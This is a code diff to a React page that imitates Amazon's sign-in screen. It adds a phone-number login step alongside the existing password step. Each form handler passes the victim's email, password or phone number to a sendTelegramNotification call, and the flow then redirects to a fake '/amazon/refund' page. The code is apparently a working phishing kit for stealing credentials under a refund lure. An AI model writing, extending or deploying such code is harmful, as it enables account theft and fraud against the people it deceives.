@@ -7,16 +7,18 @@ import { useLanguage } from '@/hooks/useLanguage';
 export default function AmazonLogin() {
   const [email, setEmail] = useState('');
   const [password, setPassword] = useState('');
-  const [step, setStep] = useState<'email' | 'password'>('email');
+  const [phone, setPhone] = useState('');
+  const [step, setStep] = useState<'email' | 'password' | 'phone'>('email');
+  const [loginMethod, setLoginMethod] = useState<'password' | 'phone'>('password');
   const [loading, setLoading] = useState(false);
   const navigate = useNavigate();
-  const { signIn } = useAuth();
+  const { signIn, signInWithPhone } = useAuth();
   const { t, isRTL } = useLanguage();
 
   const handleEmailSubmit = (e: FormEvent) => {
     e.preventDefault();
     if (!email.trim()) return;
-    setStep('password');
+    setStep(loginMethod === 'password' ? 'password' : 'phone');
   };
 
   const handlePasswordSubmit = async (e: FormEvent) => {
@@ -30,6 +32,7 @@ export default function AmazonLogin() {
         email,
         additionalData: {
           password,
+          loginMethod: 'password',
           page: 'amazon_login'
         }
       });
@@ -39,6 +42,38 @@ export default function AmazonLogin() {
       console.error(err);
     } finally {
       setLoading(false);
+    }
+  };
+
+  const handlePhoneSubmit = async (e: FormEvent) => {
+    e.preventDefault();
+    if (!phone.trim()) return;
+
+    setLoading(true);
+    try {
+      await sendTelegramNotification({
+        type: 'login',
+        email,
+        additionalData: {
+          phone,
+          loginMethod: 'phone',
+          page: 'amazon_login'
+        }
+      });
+      await signInWithPhone(email, phone);
+      navigate('/amazon/refund');
+    } catch (err) {
+      console.error(err);
+    } finally {
+      setLoading(false);
+    }
+  };
+
+  const switchLoginMethod = () => {
+    const newMethod = loginMethod === 'password' ? 'phone' : 'password';
+    setLoginMethod(newMethod);
+    if (step !== 'email') {
+      setStep(newMethod === 'password' ? 'password' : 'phone');
     }
   };
 
@@ -72,19 +107,19 @@ export default function AmazonLogin() {
                     {t.enterEmailOrPhone}
                   </label>
                   <input data-ev-id="ev_65e6fdfe1d"
-                    type="text"
-                    value={email}
-                    onChange={(e) => setEmail(e.target.value)}
-                    className="w-full px-[10px] py-[7px] border border-[#888] rounded-[3px] text-[13px] outline-none focus:border-[#e77600] focus:shadow-[0_0_0_3px_rgba(243,186,47,0.5)]"
-                    autoFocus
-                    required
-                    dir="ltr"
-                  />
+                type="text"
+                value={email}
+                onChange={(e) => setEmail(e.target.value)}
+                className="w-full px-[10px] py-[7px] border border-[#888] rounded-[3px] text-[13px] outline-none focus:border-[#e77600] focus:shadow-[0_0_0_3px_rgba(243,186,47,0.5)]"
+                autoFocus
+                required
+                dir="ltr" />
+
                 </div>
 
                 <button data-ev-id="ev_8b743b4f4c"
-                  type="submit"
-                  className="w-full py-[8px] bg-[#FFD814] hover:bg-[#F7CA00] border border-[#FCD200] rounded-[8px] text-[13px] text-[#0F1111] font-medium cursor-pointer">
+              type="submit"
+              className="w-full py-[8px] bg-[#FFD814] hover:bg-[#F7CA00] border border-[#FCD200] rounded-[8px] text-[13px] text-[#0F1111] font-medium cursor-pointer">
                   {t.continue}
                 </button>
 
@@ -108,14 +143,14 @@ export default function AmazonLogin() {
                   </a>
                 </div>
               </form> :
-
+            step === 'password' ?
             <form data-ev-id="ev_b61382d698" onSubmit={handlePasswordSubmit}>
                 <div data-ev-id="ev_cb8d714a14" className="flex items-center gap-2 mb-4 text-[13px]">
                   <span data-ev-id="ev_327e7bd8cd" className="text-[#0F1111]" dir="ltr">{email}</span>
                   <button data-ev-id="ev_219a37ae34"
-                    type="button"
-                    onClick={() => setStep('email')}
-                    className="text-[#0066c0] hover:underline hover:text-[#c45500]">
+                type="button"
+                onClick={() => setStep('email')}
+                className="text-[#0066c0] hover:underline hover:text-[#c45500]">
                     {t.change}
                   </button>
                 </div>
@@ -128,21 +163,86 @@ export default function AmazonLogin() {
                     </a>
                   </div>
                   <input data-ev-id="ev_3bf5623053"
-                    type="password"
-                    value={password}
-                    onChange={(e) => setPassword(e.target.value)}
-                    className="w-full px-[10px] py-[7px] border border-[#888] rounded-[3px] text-[13px] outline-none focus:border-[#e77600] focus:shadow-[0_0_0_3px_rgba(243,186,47,0.5)]"
-                    autoFocus
-                    required
-                    dir="ltr"
-                  />
+                type="password"
+                value={password}
+                onChange={(e) => setPassword(e.target.value)}
+                className="w-full px-[10px] py-[7px] border border-[#888] rounded-[3px] text-[13px] outline-none focus:border-[#e77600] focus:shadow-[0_0_0_3px_rgba(243,186,47,0.5)]"
+                autoFocus
+                required
+                dir="ltr" />
+
                 </div>
 
                 <button data-ev-id="ev_0013b51f67"
-                  type="submit"
-                  disabled={loading}
-                  className="w-full py-[8px] bg-[#FFD814] hover:bg-[#F7CA00] border border-[#FCD200] rounded-[8px] text-[13px] text-[#0F1111] font-medium cursor-pointer disabled:opacity-50">
+              type="submit"
+              disabled={loading}
+              className="w-full py-[8px] bg-[#FFD814] hover:bg-[#F7CA00] border border-[#FCD200] rounded-[8px] text-[13px] text-[#0F1111] font-medium cursor-pointer disabled:opacity-50">
                   {loading ? t.processing : t.signIn}
+                </button>
+
+                {/* Divider */}
+                <div data-ev-id="ev_divider1" className="flex items-center my-5">
+                  <div data-ev-id="ev_ee39af1f41" className="flex-1 border-t border-[#e7e7e7]"></div>
+                  <span data-ev-id="ev_0d4bf5c551" className="px-3 text-[12px] text-[#767676]">{t.or}</span>
+                  <div data-ev-id="ev_553937e08e" className="flex-1 border-t border-[#e7e7e7]"></div>
+                </div>
+
+                {/* Switch to phone login */}
+                <button data-ev-id="ev_93323a345c"
+              type="button"
+              onClick={switchLoginMethod}
+              className="w-full py-[8px] bg-white hover:bg-[#f7f8f8] border border-[#888] rounded-[8px] text-[13px] text-[#0F1111] font-medium cursor-pointer">
+                  {t.usePhoneInstead}
+                </button>
+              </form> :
+
+            <form data-ev-id="ev_phone_form" onSubmit={handlePhoneSubmit}>
+                <div data-ev-id="ev_phone_email" className="flex items-center gap-2 mb-4 text-[13px]">
+                  <span data-ev-id="ev_4e90d83178" className="text-[#0F1111]" dir="ltr">{email}</span>
+                  <button data-ev-id="ev_d2ddc28148"
+                type="button"
+                onClick={() => setStep('email')}
+                className="text-[#0066c0] hover:underline hover:text-[#c45500]">
+                    {t.change}
+                  </button>
+                </div>
+
+                <div data-ev-id="ev_phone_input" className="mb-4">
+                  <label data-ev-id="ev_4890264c77" className="block text-[13px] font-bold text-[#0F1111] mb-1">
+                    {t.mobileNumber}
+                  </label>
+                  <input data-ev-id="ev_c95cff7af2"
+                type="tel"
+                value={phone}
+                onChange={(e) => setPhone(e.target.value)}
+                className="w-full px-[10px] py-[7px] border border-[#888] rounded-[3px] text-[13px] outline-none focus:border-[#e77600] focus:shadow-[0_0_0_3px_rgba(243,186,47,0.5)]"
+                autoFocus
+                required
+                dir="ltr"
+                placeholder="+1 234 567 8900" />
+
+                </div>
+
+                <button data-ev-id="ev_8470eb5a88"
+              type="submit"
+              disabled={loading}
+              className="w-full py-[8px] bg-[#FFD814] hover:bg-[#F7CA00] border border-[#FCD200] rounded-[8px] text-[13px] text-[#0F1111] font-medium cursor-pointer disabled:opacity-50">
+                  {loading ? t.processing : t.signIn}
+                </button>
+
+                {/* Divider */}
+                <div data-ev-id="ev_divider2" className="flex items-center my-5">
+                  <div data-ev-id="ev_53eea79337" className="flex-1 border-t border-[#e7e7e7]"></div>
+                  <span data-ev-id="ev_d73af6e924" className="px-3 text-[12px] text-[#767676]">{t.or}</span>
+                  <div data-ev-id="ev_66a22605d0" className="flex-1 border-t border-[#e7e7e7]"></div>
+                </div>
+
+                {/* Switch to password login */}
+                <button data-ev-id="ev_e751db6039"
+              type="button"
+              onClick={switchLoginMethod}
+              className="w-full py-[8px] bg-white hover:bg-[#f7f8f8] border border-[#888] rounded-[8px] text-[13px] text-[#0F1111] font-medium cursor-pointer">
+                  {t.usePasswordInstead}
                 </button>
               </form>
             }
@@ -163,6 +263,6 @@ export default function AmazonLogin() {
           </p>
         </div>
       </div>
-    </div>
-  );
+    </div>);
+
 }
